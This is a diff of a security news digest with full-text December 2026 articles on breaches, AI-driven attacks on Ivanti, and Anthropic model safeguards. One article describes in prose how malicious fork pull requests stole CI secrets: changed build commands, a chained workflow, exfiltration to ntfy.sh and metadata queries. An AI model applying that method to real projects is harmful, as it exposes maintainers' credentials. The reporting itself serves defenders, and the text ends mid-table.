@@ -1,8 +1,1382 @@
-# CI Overwatch digest: 2026-12-22 11:17 PHT
-460 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-22 21:51 PHT
+436 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (460)
+## Attacks, Breaches & Threat Intel (436)
+### [Attackers breach Yodeck cloud, push malware to devices running customers’ screens](https://www.helpnetsecurity.com/2026/12/22/yodeck-breach-customer-data-exposed/)
+2026-12-22 · Help Net Security
+Evidence: press · single source · full text
+
+> Attackers got into the cloud infrastructure of digital signage provider Yodeck and used that access to send a malicious widget to customers’ screens
+
+Attackers got into the cloud infrastructure of digital signage provider Yodeck and used that access to send a malicious widget to customers’ screens.
+
+“On Saturday, December 19, an unauthorized party gained access to Yodeck’s cloud infrastructure. As a result, additional code was sent to Yodeck Players, which is why screens may show a blank display or behave unexpectedly. Content and data inside Yodeck accounts may also have been accessed,” the company wrote on its status page.
+
+Yodeck is a cloud-based digital signage platform customers use to manage content on TVs, monitors and advertising screens remotely. Each screen runs on a device the company calls a Player.
+
+“Our initial investigation has confirmed that account contact details were accessed, including names, email addresses, phone numbers, billing/shipping addresses (not payment details) and device location details,” Yodeck said two days after the break-in.
+
+Screens put to work mining cryptocurrency
+
+A Reddit user with a “Muni Sysadmin” tag asked Yodeck what had been pushed to the screens, and posted what they said was the support team’s reply.
+
+“It ran inside the player’s browser, where it used the device’s processing power to mine cryptocurrency and made outbound connections to external servers. That is what caused the blank screens and high CPU usage,” the reply reads.
+
+Support said that, based on its analysis so far, the code could not modify the rest of the system, and that it had seen “no connections to local devices and no signs of network scanning.” Players do not keep a network history, so support suggested checking firewall or router logs.
+
+The sysadmin’s own verdict was that “we are lucky the hackers were dumb and just tried to mine Crypto.”
+
+Customers told to hold off on confidential uploads
+
+Most screens have recovered, and the dashboard customers use to manage them returned on December 22. It was restored from a backup made on December 19, and any changes made after that will have to be redone.
+
+“Until we fully secure the platform and you receive the green light to do so, we advise against uploading new confidential content or connecting 3rd party services and feeds, even if the Dashboard is available and seems to be working fine. We will let you know when it is safe,” Yodeck cautioned.
+
+Customers should change or revoke passwords, tokens and API keys for any third-party service connected to Yodeck.
+
+The company has also published a list of domains and IP addresses used by the malware for corporate networks to block, and is warning customers to watch for phishing emails sent in its name.
+
+### [Australia Says Criminal Groups, Not State Actors, Are Behind a Wave of Cyberattacks](https://www.securityweek.com/australia-says-criminal-groups-not-state-actors-are-behind-a-wave-of-cyberattacks/)
+2026-12-22 · SecurityWeek
+Evidence: press · single source · full text
+
+> The wave of cyberattacks most notably wrought havoc at Australia’s biggest supermarket chain, Woolworths, which suspended online shopping and grocery deliveries for the rest of...
+
+Data breaches targeting dozens of Australian businesses and institutions this month were orchestrated by criminal syndicates overseas, rather than by state actors, cybersecurity officials in Australia said Tuesday.
+
+The wave of cyberattacks most notably wrought havoc at Australia’s biggest supermarket chain, Woolworths, which suspended online shopping and grocery deliveries for the rest of the year after personal information belonging to millions of customers was exposed. The shift to manual systems when the company took parts of its operations offline caused days of empty shelves in some grocery stores, although supplies were returning to normal Monday.
+
+The Woolworths hack was just one in a seemingly daily stream of such breaches in recent weeks, but officials hadn’t disclosed who they believed was behind the attacks until Tuesday.
+
+“We assess that almost all cyberattacks in the public domain are caused by well-resourced and capable cybercriminals located in a variety of locations offshore,” Abigail Bradshaw, the head of the Australian Cyber Security Centre, told reporters in Sydney.
+
+Officials believed the perpetrators were “connected with criminal syndicates, not state-based actors,” Bradshaw said.
+
+Cyberattackers are seeking financial gain
+
+The officials were responding to breaches that, as well as Woolworths, targeted Australia’s national postal service, New South Wales state’s legal aid service, fertility clinic chain Monash IVF, and Bunnings, the country’s biggest hardware store chain, among dozens of others. However, Bradshaw sought to quell fears that the perpetrators specifically sought to cause widespread disruption to society.
+
+Advertisement. Scroll to continue reading.
+
+“We have information that confirms that those behind the substantial number of the attacks here in Australia are motivated by access to sensitive information which can be leveraged for financial gain,” she said.
+
+Officials viewed the attacks as opportunistic rather than as part of a deliberate strategy to target Australia, Bradshaw added. The explosion in such breaches in Australia has come as countries across the globe have experienced a surge in similar attacks.
+
+Some have been attributed to hostile foreign states. The European Union this month imposed new sanctions on an Iranian cyber military unit after hacks in October that incapacitated refrigeration systems and forced closures of hundreds of grocery stores.
+
+While the escalation in cyberattacks has been attributed by many analysts to the capacity of artificial intelligence technologies to facilitate breaches more quickly and easily than before, how many of the Australian hacks were driven by AI wasn’t known. The scale of the incidents, however, was “unprecedented,” Prime Minister Anthony Albanese said Tuesday.
+
+“Incidents like these aren’t new, but they are increasing in speed, in sophistication and in persistence,” he said.
+
+Australians are urged not to stock up
+
+Woolworths was targeted by hackers on Dec. 4 and Dec. 8, exposing records belonging to about 14 million Australian customers. The information included names, addresses and other contact details, as well as dates of birth. Payment information wasn’t stolen, according to the company.
+
+After days of reports about empty aisles in some grocery stores in Australia’s biggest cities and overflowing shelves in others, Albanese met with his Cabinet on Monday to discuss the cyberattacks. Afterward, he urged the public to adopt online security practices such as using passkeys instead of passwords, enabling multifactor authentication and keeping software updated.
+
+However, he stopped short of echoing the guidance supplied by cybersecurity officials in neighboring New Zealand, who have suggested the public open accounts with multiple banks and stock up on essential supplies in case of ongoing disruption to technology.
+
+“My message to Australians is shop as you normally would, buy what you need, and treat retail workers, importantly, with respect,” he said.
+
+In New Zealand, where Woolworths is one of two major grocery store chains, online shopping and deliveries have also been halted and it later emerged that millions of New Zealanders’ details had also been exposed.
+
+It wasn’t known when online services would fully resume for Woolworths shoppers in either country, but chief executive Amanda Bardwell said Thursday that she hoped it would be “well before Easter.”
+
+### [Yazio breach exposes deeply personal data of millions of users](https://www.malwarebytes.com/blog/data-breaches/2026/12/yazio-breach-exposes-deeply-personal-data-of-millions-of-users)
+2026-12-22 · Malwarebytes Labs
+Evidence: first-party · 2 sources · full text
+
+> Services like Malwarebytes Personal Data Remover, available in the US, can reduce the amount of personal information scammers can find about you on people-search sites and in...
+
+In this article
+
+A breach at Yazio has affected 26.5 million users worldwide
+
+Exposed data may include names, dates of birth, weight, height, and dietary goals
+
+Watch out for fake subscription or billing emails that use your genuine account details
+
+Yazio, a popular calorie-counting app, has confirmed that an attacker got into its systems and accessed user data, including sensitive health and fitness information. Around 26.5 million people worldwide have been affected.
+
+Yazio GmbH is a German health and fitness software company. Its nutrition tracker of the same name is available in more than 150 countries and has over 50 million downloads on Google Play alone. Users log meals, track their weight, and set dietary goals. The company says it has reached more than 100 million users worldwide.
+
+An attacker used compromised login credentials to access one of Yazio’s internal data analytics systems. The breach happened between November 15 and 16, and Yazio discovered it on November 18. Yazio first notified users on December 2.
+
+Yazio has since filed breach notifications with the California and Texas attorneys general. The Texas filing lists 26.5 million affected people. Yazio told Business Insider the incident involved about 23% of its worldwide user base and that the attacker had demanded money. The company says it did not comply with the demand.
+
+What data was exposed?
+
+Depending on what information you shared with Yazio, the exposed data may include:
+
+Name and email address
+
+Date of birth
+
+Weight, height, and dietary goals
+
+Subscription and invoice information
+
+City or ZIP/postal code, for a small number of users
+
+Data tied to connected services such as the Polar fitness platform, for a small number of users
+
+Yazio says the attacker did not get passwords, full credit card numbers, or bank account numbers. It also says no data in users’ accounts was changed or deleted. Not every category of exposed data applies to every account.
+
+Even without passwords or card numbers, the data still carries risks:
+
+Health-related details like weight, height, and dietary goals are personal. Combined with a name, email address, and date of birth, they build a detailed profile of you. Scammers could use this information to target you with personalized weight-loss, fitness, or health-related scams.
+
+Yazio itself warns that the data could be used in phishing scams that reference genuine billing details. A fake email about a problem with your Yazio subscription that quotes your real invoice could be much harder to spot.
+
+How to stay safe
+
+If you use or have previously used Yazio, follow the company’s advice and updates. You can also:
+
+Check your email. Yazio is notifying affected users in batches, so your notice may still be on its way. However, if you used the app without registering or have since deleted your account, the company may not be able to contact you.
+
+Be wary of messages that claim to be from Yazio. Genuine emails come from addresses ending in yazio.com, such as help@yazio.com and noreply@yazio.com. Yazio says it will never ask for your password or payment details by email.
+
+Consider a data removal service. Services like Malwarebytes Personal Data Remover, available in the US, can reduce the amount of personal information scammers can find about you on people-search sites and in data broker databases.
+
+Although Yazio says passwords weren’t affected, if you reuse your Yazio password across other accounts, take this opportunity to set a different, strong password for each one.
+
+For more general advice if you were involved in a data breach, read: Involved in a data breach? Here’s what you need to know.
+
+Something feel off? Check it before you click.
+
+Malwarebytes Scam Guard helps you analyze suspicious links, texts, and screenshots instantly.
+
+Available with Malwarebytes Premium Security for all your devices, and in the Malwarebytes app for iOS and Android.
+
+### [1 Million Email Addresses Exposed in Nestle Data Breach](https://www.securityweek.com/1-million-email-addresses-exposed-in-nestle-data-breach/)
+2026-12-22 · SecurityWeek
+Evidence: press · single source · full text
+
+> Nestle refrained from naming the threat actor responsible for the attack and did not comment on the ransom demand
+
+Over 1 million email addresses were likely exposed in a data breach the Swiss food and beverage company Nestle suffered earlier this month.
+
+The incident came to light on December 7, when Nestle said it was investigating a potential cyberattack amid hacker claims of data theft.
+
+Three days later, the company confirmed unauthorized access to employee, consumer, and partner data and said it launched an investigation with help from external cybersecurity specialists. The company’s operations were not affected.
+
+“Nestle is informing the relevant authorities and, where appropriate, individuals. The company takes this situation very seriously and regrets the concern this may cause,” Nestle said in a brief statement.
+
+While the company did not say how many individuals were potentially impacted, data breach notification service HaveIBeenPwned says over 1 million email addresses were exposed.
+
+The site obtained a copy of Nestle’s Entra ID directory that the emerging extortion group The Cabal published online.
+
+Advertisement. Scroll to continue reading.
+
+The leaked data also includes names, phone numbers, job titles, employers, and geographic locations, HaveIBeenPwned says.
+
+In addition to The Cabal, the hacking group Emperador also claimed the attack on Nestle, saying it stole 51GB of data and demanding an $80 million ransom in Bitcoin or Monero.
+
+Previous analysis of the samples the two groups shared on their leak sites showed that they include identical records, suggesting a common source.
+
+Nestle refrained from naming the threat actor responsible for the attack and did not comment on the ransom demand.
+
+### [Cyberattack Disrupts Healthcare Platform Used by 65,000 US Practitioners](https://www.securityweek.com/cyberattack-disrupts-healthcare-platform-used-by-65000-us-practitioners/)
+2026-12-22 · SecurityWeek
+Evidence: press · single source · full text
+
+> Some functions, including electronic prescribing and third-party integrations, will remain unavailable during the first stage of recovery
+
+A cyberattack targeting healthcare software provider AdvancedMD has been disrupting medical practices across the United States.
+
+The Utah-based company’s cloud platform serves more than 65,000 healthcare practitioners across more than 14,000 medical practices, as well as more than 900 medical billing firms.
+
+AdvancedMD shut down its entire platform on December 17 after discovering unauthorized activity on its systems. The shutdown disrupted access to medical records, appointment scheduling, electronic prescribing, telehealth, and billing services.
+
+“The service interruption was the result of this proactive security measure, not the intrusion itself,” AdvancedMD explained in a security incident notice.
+
+The company’s platform is expected to remain offline on Tuesday. Some functions, including electronic prescribing and third-party integrations, will remain unavailable during the first stage of recovery. All users will be required to change their passwords before regaining access.
+
+AdvancedMD currently does not believe the incident involved customer or patient personal or protected health information.
+
+Advertisement. Scroll to continue reading.
+
+The company has not disclosed the nature of the attack, and no known cybercrime group appears to have claimed responsibility.
+
+Affected customers include mental healthcare giant LifeStance Health, which disclosed a third-party data breach earlier this month. There does not seem to be any connection between the incidents.
+
+Alaska-based Northern Neurology is also impacted. It has asked patients to bring copies of medical records, imaging reports and laboratory results to appointments.
+
+Ohio-based mental healthcare provider The Affinity Center said its staff cannot access patient charts, appointment schedules or portal messages, and is experiencing prescription processing issues.
+
+Meanwhile, a proposed class action was filed against AdvancedMD in federal court in Utah on Monday on behalf of affected healthcare providers.
+
+The lawsuit alleges that despite advertising tested disaster recovery capabilities, AdvancedMD failed to provide alternative ways to access essential information during the shutdown, resulting in financial losses.
+
+### [Archetyp dark web marketplace admin gets nine years in prison](https://www.bleepingcomputer.com/news/security/archetyp-dark-web-marketplace-admin-gets-nine-years-in-prison/)
+2026-12-22 · Bleeping Computer
+Evidence: press · single source · full text
+
+> The founder of Archetyp Market, the world's largest dark web drug marketplace before its shutdown in June 2025, was sentenced to nine years in prison in Germany on Thursday
+
+The founder of Archetyp Market, the world's largest dark web drug marketplace before its shutdown in June 2025, was sentenced to nine years in prison in Germany on Thursday.
+
+The same day, the Regional Court of Frankfurt am Main in Germany also ordered the confiscation of approximately €176 million (around $188 million).
+
+Archetyp Market was an infamous darknet drug marketplace that operated for five years, from May 2020 until June 2025, when it was taken down following a joint law enforcement action codenamed 'Operation Deep Sentinel,' led by German police and supported by Europol and Eurojust.
+
+As part of Operation Deep Sentinel, investigators in the Netherlands shut down Archetyp's infrastructure, while Spanish police arrested a 30-year-old German national in Barcelona suspected of being Archetyp Market's administrator. Authorities also arrested one Archetyp Market moderator and six of the marketplace's top vendors in Germany and Sweden.
+
+Investigators identified the suspects using intelligence collected after takedowns of other dark web markets, including Bohemia, Nemesis, Tor2Door, and Kingdom Market.
+
+Over its five years of activity, more than 3,200 registered Archetyp Market vendors sold high volumes of drugs, including cocaine, amphetamines, heroin, cannabis, MDMA, and synthetic opioids like fentanyl, to more than 600,000 registered customer accounts.
+
+Before its shutdown, the marketplace had over 612,000 users and a total transaction volume of over €330 million (over $352 million) in Monero involving approximately 6.9 tonnes of illicit substances.
+
+"The court established that the founder managed the marketplace with the assistance of several moderators and provided and maintained the technical infrastructure that enabled vendors to sell illicit goods. Through commissions on transactions and fees charged to vendors, the founder generated approximately EUR 20 million in personal profits," Eurojust said on Tuesday.
+
+"The evidence secured during the investigation has also enabled national authorities to take action against vendors and buyers operating on the platform, with further investigative activities continuing through international cooperation."
+
+Although sentencing took place on December 17, 2026, the judgment is not yet final, according to a Eurojust press release.
+
+Last month, authorities arrested 354 suspects as part of Operation TorNado, a joint international operation that ran from May 2025 to October 2026 and targeted vendors and buyers on the Archetyp, Tor2Door, Bohemia, Nemesis, and Kingdom dark web marketplaces.
+
+Operation TorNado followed similar actions over the last six years, including DisrupTor in 2020 (which led to 179 arrests), Dark Huntor in 2021 (in which 150 more high-volume darknet vendors were apprehended), and RapTor in May 2025 (which led to the arrest of another 270 dark web vendors and buyers).
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Police arrest 354 suspects in dark web cybercrime crackdown
+
+Police arrests 270 dark web vendors, buyers in global crackdown
+
+Webz.io launches self-service dark web APIs with free monthly credits
+
+### [Malicious GitHub pull requests expose secrets without a single code merge](https://www.csoonline.com/article/4264380/malicious-github-pull-requests-expose-secrets-without-a-single-code-merge.html)
+2026-12-22 · CSO Online
+Evidence: press · single source · full text
+
+> SafeDep found that the attacker exploited this behavior by modifying commands that projects’ build systems automatically execute
+
+Opening a pull request is a necessary first step towards contributing code to an open-source project. But security researchers are warning of an attack that abuses this process to run malicious code inside a project’s automated build environment, potentially exposing credentials and other sensitive information without getting a single line of code merged.
+
+SafeDep researchers found that an attacker used a single GitHub account to submit malicious pull requests to nine open-source projects, including Google Gemini CLI, Supabase, Excalidraw, tRPC, Material UI and Chakra UI. The pull requests were never merged, but that did not stop the projects’ continuous integration (CI) pipelines and preview build systems from executing attacker-controlled code.
+
+The attack took place on December 18 and 19, with the malicious pull requests triggering automated builds within seconds of being submitted. SafeDep traced the activity to a GitHub account named massimotest2028, which opened pull requests with seemingly routine descriptions before closing them shortly after the payloads had executed.
+
+The most significant compromise involves Gemini CLI, where the attacker managed to capture the project’s Gemini API key and publish it in an encrypted GitHub Actions workflow. Another affected project, Genesis, exposed information about a private repository and the names and lengths of CI secrets.
+
+Seven other projects executed the malicious scripts in their preview build environments and transmitted encrypted data to an external service. However, SafeDep could not establish whether those uploads contained credentials or other secrets.
+
+Malicious pull requests exploited automated builds
+
+The attack relied on a weakness in how projects handle contributions from external GitHub forks. Developers commonly use forks to propose changes to repositories they do not control, submitting their modifications through pull requests for maintainers to review.
+
+To speed up this process, projects often configure automated workflows to build and test proposed changes as soon as a pull request arrives. The problem arises when those workflows execute untrusted code in an environment that has access to sensitive credentials.
+
+SafeDep found that the attacker exploited this behavior by modifying commands that projects’ build systems automatically execute. These included npm build and test commands, as well as Python package installation routines.
+
+In Gemini CLI’s case, the attacker took advantage of a chained GitHub Actions workflow. While the initial workflow triggered by a fork pull request did not have access to secrets, a subsequent workflow running under the main repository’s context checked out the attacker’s code and executed it with the project’s Gemini_API_KEY available in its environment.
+
+The malicious script encrypted the API key using an RSA public key controlled by the attacker and saved the resulting data to a file that the workflow subsequently uploaded as a public GitHub Actions artifact.
+
+SafeDep said the artifact contained an encrypted version of the 39-character API key and remained publicly downloadable until December 25. Although the encryption prevents outsiders from reading the captured credential, the attacker holding the corresponding private key could decrypt it.
+
+Google did not immediately respond to CSO’s request for comment.
+
+A similar approach compromised Genesis, where a malicious Python build backend executed during package installation and collected information about a private plugin repository, along with the names and lengths of environment variables and secrets.
+
+Supabase and six others also ran the attacker’s code
+
+The campaign extended beyond GitHub Actions to preview builds hosted on Vercel and Netlify, which automatically generate temporary deployments for proposed changes.
+
+SefeDep found that the attacker submitted five pull requests to Supabase within an hour, each modifying the commands executed during its Vercel preview build. The malicious scripts collected environment information, encrypted the data and sent it to attacker-controlled topics on ntfy.sh, a notification and messaging service.
+
+The same approach was used against Excalidraw, tRPC, Material UI, Chakra UI, nodejs.org and Strapi’s documentation repository. Material UI’s preview builds ran on Netlify, while the other projects used Vercel, which did not immediately respond to CSO’s request for comment.
+
+The researchers also found later versions of the payload attempted to retrieve temporary cloud credentials from build environments, including by querying cloud metadata services. However, evidence available to SafeDep does not establish whether those attempts succeeded.
+
+nodejs.org subsequently confirmed to SafeDep that its preview environment contained only information intended to be public, and that no secrets were exposed. The contents of the encrypted uploads from the other preview environments could not be independently verified by SafeDep.
+
+SafeDep researchers warned maintainers against running fork-controlled code in privileged GitHub Actions workflows. Other recommendations included restricting secrets available to preview deployments, and requiring approval before building contributions from external forks. Potentially exposed credentials were asked to be rotated, along with an investigation of the artifacts and build logs generated during the campaign.
+
+### [Ivanti down and out: Pulls IT service management cloud offline after AI-powered attack](https://www.theregister.com/security/2026/12/22/ivanti-down-and-out-pulls-it-service-management-cloud-offline-after-ai-powered-attack/5318108)
+2026-12-22 · The Register Security
+Evidence: press · single source · full text
+
+> "At this time, we do not believe that there is a Zero-day vulnerability being used in these attacks
+
+Corporate IT helpdesks and hubs are feeling the pain after Ivanti pulled its entire cloud-hosted IT Service Management (ITSM) platform offline in the wake of an AI-powered attack that handed hackers the credentials to customers' IT environments. The enterprise software slinger said in a security advisory that it first spotted suspicious activity in one of its cloud environments on December 17. By December 20, it was observing suspicious logins across additional environments, initially originating from Hong Kong, mainland China, and Singapore, prompting it to suspend all ITSM cloud services. "This has been an automated attack originating from AI tooling, including at least ARTEX, that has abused legitimate functionality," Ivanti said. "At this time, we do not believe that there is a Zero-day vulnerability being used in these attacks." Ivanti said the attackers accessed a database containing credentials customers had entrusted to its ITSM platform and that it has since received reports that those credentials were used for nefarious purposes in a limited number of customers' environments. The vendor said it is aware of a "handful" of customers whose data may have been compromised and had contacted those affected, though it stopped short of providing a precise figure. Microsoft said it has been tracking a campaign targeting Ivanti-related service principals and application integrations in customers' Entra ID tenants since December 19. The Windows maker has assigned the attackers the moniker Storm-3429. The miscreants have used compromised application credentials to access Microsoft Graph, conduct reconnaissance, search mailboxes, and establish persistent access to customers' environments. "We assess that the threat actor used an agentic offensive framework (AOF) to automate the activity," Microsoft's threat intelligence team said. "This highlights how attackers can combine compromised application credentials with AI-enabled tooling to accelerate reconnaissance and access to organizational resources without requiring interactive user sign-ins." Depending on the permissions customers granted their Ivanti integrations, the stolen credentials could give attackers access to connected mailboxes as well as directory and device data held in Microsoft's Entra ID and Intune. Ivanti wants customers to change any credentials and secrets that may have been exposed without waiting for ITSM to come back online. The vendor recommends starting with those used to access email and collaboration tools and identity management systems. Microsoft says customers should also check for rogue credentials added to applications and look for unusual service principal sign-ins. For customers wondering when they'll be able to get back to dealing with their IT tickets, Ivanti has little in the way of good news. The vendor has yet to provide an estimated time for service restoration and says the nature of the ARTEX attack ruled out switching customers over to its disaster recovery infrastructure. Customers hoping to get their hands on a backup or an export of outstanding support tickets to keep their service desks ticking over in the meantime are similarly out of luck. "All Ivanti resources are prioritizing containment and recovery actions," the vendor said. While Ivanti says its ITSM cloud infrastructure and codebase are separate from those underpinning its other products, its efforts to contain the attack are causing disruption elsewhere in its portfolio. Geographic IP restrictions imposed by the vendor mean Ivanti Neurons agents in Singapore, Beijing, Hong Kong, and Shanghai may also find themselves locked out. Ivanti has also advised customers running on-premises versions of its ITSM software to disable anonymous user functionality as a precaution. As of Tuesday morning, Ivanti's cloud status page continues to list the incident as unresolved. ®
+
+### [Anthropic puts limits on Claude Opus 5.6’s hacking skills](https://www.helpnetsecurity.com/2026/12/22/anthropic-introduces-claude-opus-5-6-and-sonnet-5-6/)
+2026-12-22 · Help Net Security · Anthropic
+Evidence: press · single source · full text
+
+> For organizations integrating Claude into security workflows, access requirements and model restrictions could affect the completion of automated vulnerability assessments,...
+
+Anthropic introduced Claude Opus 5.6 and Sonnet 5.6, expanding their capabilities in software development, vulnerability discovery, and analysis. The company delayed the general release of Opus 5.6 to strengthen safeguards against misuse.
+
+Customers participating in Anthropic’s Cyber Verification Program found that Opus 5.6 matched or exceeded Mythos 5.2 in vulnerability discovery. In some cases, the model uncovered security flaws in code that Mythos 5.2 had already examined.
+
+Vulnerability discovery
+
+Opus 5.6 scored 91.2% on Anthropic’s CVE Rediscovery benchmark, which evaluates a model’s ability to rediscover known software vulnerabilities. Mythos 5.2 scored 91%, Opus 5.5 scored 81.2%, and Sonnet 5.6 achieved 85.6%, up from Sonnet 5.5’s 82.5%.
+
+Anthropic conducted the evaluations with cybersecurity and biological safety controls disabled. Security professionals using the publicly available models may encounter restrictions when attempting to reproduce these results.
+
+For application security teams, improvements in vulnerability discovery could help expand code security assessments and investigate potential flaws that require manual research. Organizations will need verification procedures to assess AI-generated findings before acting on them.
+
+Software debugging and root-cause analysis
+
+Anthropic’s customer evaluations examined how the models investigate software failures, gather evidence, and check their findings.
+
+Klarna tested Opus 5.6 against previous production investigations involving its purchase-flow systems. The evaluation covered software debugging and root-cause analysis, with the model working without prior knowledge of the investigation outcomes.
+
+“I replayed nine past production investigations with Claude Opus 5.6, debugging and root-cause analysis across our purchase-flow systems. Each run was blind. At Medium effort it beat Opus 5.5 on all nine cases, with about a third of the false or unsupported claims. Every false claim in an investigation costs an engineer time on the wrong lead. It never contradicted a core finding,” said Igor Slutskii, Director of Engineering at Klarna.
+
+The findings have implications for incident investigations, where unsupported conclusions can lead responders to examine unrelated systems, overlook the source of a failure, or pursue remediation that does not address the underlying problem.
+
+Security teams could use these capabilities to examine application behavior, investigate system failures, and correlate findings across sources. Human verification remains necessary when AI-generated conclusions inform incident response or changes to production systems.
+
+Cybersecurity safeguards and access restrictions
+
+The cybersecurity safeguards carry over from the 5.5 models and are designed to stop Claude from tasks like writing software exploits. Anthropic added new safeguards for cryptography and expanded the ones for biological research.
+
+Requests that trigger certain safeguards may be redirected to earlier Claude models. The controls can affect legitimate research conducted by security professionals.
+
+Safeguard trigger rates in testing, December 2026. (Source: Anthropic)
+
+“At present, the safeguards are conservative, and we know they might prevent some users from doing valuable work,” the company said.
+
+The company is using its Cyber Verification Program to manage access to restricted cybersecurity capabilities. The company has simplified applications for Defense Access, accelerated reviews, and reduced erroneous security-related blocks by at least 60% for users with this access.
+
+For organizations integrating Claude into security workflows, access requirements and model restrictions could affect the completion of automated vulnerability assessments, penetration testing, malware analysis, and reverse engineering tasks.
+
+Anthropic also introduced restrictions on research involving LLM pretraining with Opus 5.6. Requests that trigger these safeguards are redirected to Opus 5.5. The restrictions target pretraining research and do not extend to routine coding or machine learning work.
+
+Enterprise security and availability
+
+Anthropic offers Enterprise Frontier Safeguards to help organizations protect sensitive information and maintain control over encrypted data.
+
+Data handling requirements are relevant to security teams using AI models to examine proprietary source code, vulnerability reports, incident records, and information about internal infrastructure. Organizations should review applicable retention policies and access controls before incorporating these models into security operations.
+
+Claude Opus 5.6 and Sonnet 5.6 are available through Claude, Claude Code, the Claude Platform, Amazon Bedrock, Google Cloud, and Microsoft Foundry.
+
+Sonnet 5.6 replaces Sonnet 5.5 as the default model for users on Claude’s free plan.
+
+API pricing remains unchanged from the previous generation. Opus 5.6 costs $4 per million input tokens and $20 per million output tokens. Sonnet 5.6 costs $2 and $10, respectively.
+
+### [Ivanti shuts down ITSM cloud services after AI-driven cyberattack](https://www.bleepingcomputer.com/news/security/ivanti-suspends-itsm-cloud-environments-after-ai-powered-cyberattack/)
+2026-12-22 · Bleeping Computer
+Evidence: press · single source · full text
+
+> Ivanti suspended all IT Service Management (ITSM) cloud environments on Monday to respond to an AI-powered cyberattack that first affected the Washington (WAZ) data center region
+
+Ivanti suspended all IT Service Management (ITSM) cloud environments on Monday to respond to an AI-powered cyberattack that first affected the Washington (WAZ) data center region.
+
+After Ivanti implemented earlier restrictions (including VPN/service lockouts and access limits) to contain the attack first detected on Thursday, the malicious activity spread to other environments around December 20, prompting the company to take all ITSM cloud landscapes offline on December 21.
+
+"Beginning on December 20, Ivanti began observing activity in additional environments which included suspicious login activity initially originating from Hong Kong, China and Singapore, however we believe the threat actor may pivot to using additional regions. As a result, Ivanti has suspended all service to ITSM cloud environments as our security investigation continues," it said.
+
+"We are only aware of a handful of customers whose data may have been impacted, and we have been in contact with these customers. Currently, we are not aware of any other customer data being impacted. If we determine that additional customer data was affected, we will notify impacted customers directly in line with Ivanti's contractual and legal obligations."
+
+The company says the attackers used AI tools like the ARTEX penetration testing framework to abuse legitimate ITSM functionality.
+
+The incident is isolated to the ITSM service, which Ivanti says is hosted in its own cloud environment. Additionally, the company said that the ITSM codebase is not shared with other Ivanti products, and the CI/CD environments and source code for Ivanti products are isolated from one another.
+
+Ivanti advised customers to suspend Anonymous User functionality to secure their ITSM environment and shared indicators of compromise (IOCs) to help security teams detect and contain potential malicious activity.
+
+"We are working to restore functionality as quickly as possible. We do not yet have an estimated time for restoration, and we do not want to give you a date we cannot stand behind," Ivanti added. "The teams are and have been working continuously to resolve the security incident, and we will continue to share information as it is available."
+
+While Ivanti believes no zero-day exploit was involved in the incident, it patched a maximum-severity ITSM flaw earlier this month that can be exploited to gain remote code execution on vulnerable systems.
+
+Stolen secrets used in Entra ID attacks
+
+Ivanti customers have also reported that threat actors used stolen client secrets to authenticate to Microsoft Entra ID tenants, search victims' mailboxes, and establish persistence.
+
+Microsoft has linked this campaign to a threat group it tracks as Storm-3429, confirming the Ivanti customer reports and that the attackers used an agentic offensive framework (AOF) to automate the attack.
+
+"Since December 19, Microsoft has detected a campaign targeting Ivanti's service principals and application integrations normally created under Microsoft Entra ID tenants," Microsoft said. "Tracked as Storm-3429, the activity involved unauthorized access and use of application credentials used to access Microsoft Graph, conduct reconnaissance, search mailboxes, and establish persistent access."
+
+This follows a warning from the US Cybersecurity and Infrastructure Security Agency (CISA) earlier this month about threat actors using AI tools to target federal agencies.
+
+In a November FLASH advisory, the FBI also warned that malicious actors are using the ARTEX AI-powered penetration testing framework to automate cyberattacks against organizations worldwide.
+
+Similar advisories and reports from the United Kingdom National Cyber Security Centre's (NCSC-UK), the Canadian Centre for Cyber Security (Cyber Centre), the Google Threat Intelligence Group, and Microsoft also warned of a surge of AI-enabled cyberattacks in recent months.
+
+Breaches at the Central Intelligence Agency (CIA), the Office of the Director of National Intelligence (ODNI), and the National Geospatial-Intelligence Agency, and more recently at the US Justice Department, were also linked to ARTEX-powered cyberattacks.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+AI-powered ARTEX attacks target US chipmakers, federal agencies
+
+US Justice Department confirms cyberattack amid AI hacking wave
+
+Ivanti warns of max-severity ITSM remote code execution flaw
+
+Italy and Switzerland warn of autonomous AI-driven cyberattacks
+
+Barracuda links cloud breach to ARTEX AI-powered cyberattack
+
+### [Australia’s Cyber Incidents: Lessons in Exposure Management and Risk Reduction](https://blog.qualys.com/qualys-insights/2026/12/22/australia-december-2026-cyber-incidents-nemesiis)
+2026-12-22 · Qualys Blog · Qualys
+Evidence: first-party · 35 sources · full text
+
+> Emerging Critical Vulnerabilities and Exploitation Trends Understanding NemesIIS (CVE-2026-142748) NemesIIS (CVE-2026-142748) is a critical code injection vulnerability (CVSS...
+
+Executive Summary
+
+Between November 22 and December 11, 2026, reports of cyber incidents emerged across multiple Australian industries, including retail, hospitality, healthcare, financial services, logistics, technology, and government, highlighting the breadth of cyber exposure across sectors. Amid the wave, a critical Microsoft flaw caused the patch window to collapse. NemesIIS (CVE-2026-142748, CVSS 9.8) allows a single unauthenticated HTTP request to execute code on IIS servers hosting classic ASP.NET. Microsoft patched it on December 8. Attackers exploited it within a day, and ASD’s ACSC confirmed Australian victims on December 10.
+
+This blog covers what happened, how to fix NemesIIS, and how to manage exposures quickly enough to keep up with the next wave.
+
+Australian Cyber Incidents and NemesIIS: At a Glance
+
+The following figures highlight the scale of publicly disclosed cyber incidents across Australia, the extent of observed NemesIIS exploitation, the severity of the vulnerability, and the time between patch availability and observed exploitation.
+
+Metric
+
+Figure
+
+Source
+
